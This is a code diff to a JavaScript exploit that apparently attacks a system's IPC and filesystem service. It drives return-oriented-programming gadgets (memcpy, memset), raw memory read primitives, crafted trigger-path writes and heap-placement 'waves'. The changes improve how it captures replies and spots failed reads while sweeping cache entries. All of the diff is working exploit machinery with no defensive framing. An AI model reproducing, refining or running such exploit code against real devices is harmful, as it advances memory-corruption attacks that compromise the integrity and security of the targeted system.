@@ -2917,6 +2917,11 @@ const TRIGGER_PATH_BYTES = TRIGGER_AIM + TRIGGER_HEADER_BYTES + 1;
  * request per nul-write segment, restored by the frame before every send.
  */
 const TRIGGER_TEMPLATE_STRIDE = 0x80;
+/*
+ * One reply slot per copy: the CMIF header a GetEntryType leaves at +0x10, four words of magic,
+ * padding, result and first output. Seven slots fit the 0x100 page the reply table lives in.
+ */
+const WRITE_REPLY_BYTES = 16;
 
 /*
  * The production header, verbatim from config.CACHE_ALIAS_PREFIX: the entry's logical offset
@@ -3100,12 +3105,14 @@ function buildTriggerWrites(packet, source, templates, replies) {
 
         /*
          * The seven copies share one packet, so each reply overwrites the last and only the
-         * final one survives. Copy the reply's first word out right after its own send: seven
-         * slots, labelled by the path end each copy installs, the way the production harness
-         * names its waves. A copy whose reply differs from its siblings is the one that failed.
+         * final one survives. Copy the reply's CMIF header out right after its own send: the
+         * HIPC word pair at +0 is identical for every reply that came back, while the result
+         * at +0x18 says whether the service processed this path. A slot that still holds the
+         * request's command word means that copy never got a reply at all.
          */
         steps.push({fn: GADGET_MEMCPY,
-            args: [replies + BigInt(index * 8), packet, 8n, 0n]});
+            args: [replies + BigInt(index * WRITE_REPLY_BYTES), packet + 0x10n,
+                BigInt(WRITE_REPLY_BYTES), 0n]});
         index++;
     }
 
@@ -3831,14 +3838,37 @@ function packetHead(packet) {
 }
 
 /*
+ * The byte a read leaves behind when it transfers nothing. The two read paths prime their
+ * buffer with it, so a storage that answers result 0 without filling the buffer reads as a
+ * failed read instead of handing the prime back as content: without that, a dead storage and
+ * an untouched cache entry both read `original`, and the sweep cannot tell them apart.
+ */
+const READBACK_PRIME = 0xA5;
+
+function isUntouchedRead(buffer) {
+    for (let index = 0; index < READBACK_BYTES; index++) {
+        if ((Number(read8(buffer + BigInt(index))) & 0xff) !== READBACK_PRIME) {
+            return false;
+        }
+    }
+
+    return true;
+}
+
+/*
  * 16 bytes read through an opened storage, as hex. A read allocates one 0x4000 block in the FS
  * heap and frees it, so both offsets are read together and the wave's baseline is taken after
  * them: the transient must not sit in the window the guards are measured in.
  */
 function readStorageHex(handle, offset, buffer) {
+    call_rop(GADGET_MEMSET, buffer, BigInt(READBACK_PRIME), BigInt(READBACK_BYTES));
     const read = ipcStorageRead(handle, offset, READBACK_BYTES, buffer);
 
     if (read.error !== 0) {
+        return null;
+    }
+
+    if (isUntouchedRead(buffer)) {
         return null;
     }
 
@@ -3891,6 +3921,7 @@ function buildDomainReadPacket(packet, objectId, offset, size, outputBuf) {
 function readDomainStorageHex(session, objectId, offset, buffer) {
     const packet = allocPage(0x2000);
 
+    call_rop(GADGET_MEMSET, buffer, BigInt(READBACK_PRIME), BigInt(READBACK_BYTES));
     buildDomainReadPacket(packet, objectId, offset, READBACK_BYTES, buffer);
     const transport = Number(sendIPC(session, packet)) >>> 0;
 
@@ -3907,6 +3938,10 @@ function readDomainStorageHex(session, objectId, offset, buffer) {
     const result = Number(read32(packet + BigInt(DOMAIN_RESULT))) >>> 0;
 
     if (result !== 0) {
+        return null;
+    }
+
+    if (isUntouchedRead(buffer)) {
         return null;
     }
 
@@ -4564,9 +4599,13 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             entry.label + ":0x" + (Number(read32(entry.item.packet)) >>> 0).toString(16)).join(",");
 
         const writeEnds = nulWrites(TRIGGER_ALIAS_PREFIX).map(item => item.end);
-        const writesText = writeEnds.map((end, index) =>
-            "e" + end + ":" + read64(prepared.writeReplies + BigInt(index * 8)).toString(16))
-            .join(",");
+        const writesText = writeEnds.map((end, index) => {
+            const slot = prepared.writeReplies + BigInt(index * WRITE_REPLY_BYTES);
+            const magic = Number(read32(slot)) >>> 0;
+            const result = Number(read32(slot + 8n)) >>> 0;
+
+            return "e" + end + ":" + magic.toString(16) + "/" + result.toString(16);
+        }).join(",");
 
         const sweepText = [
             "Sweeping f=" + fTry,
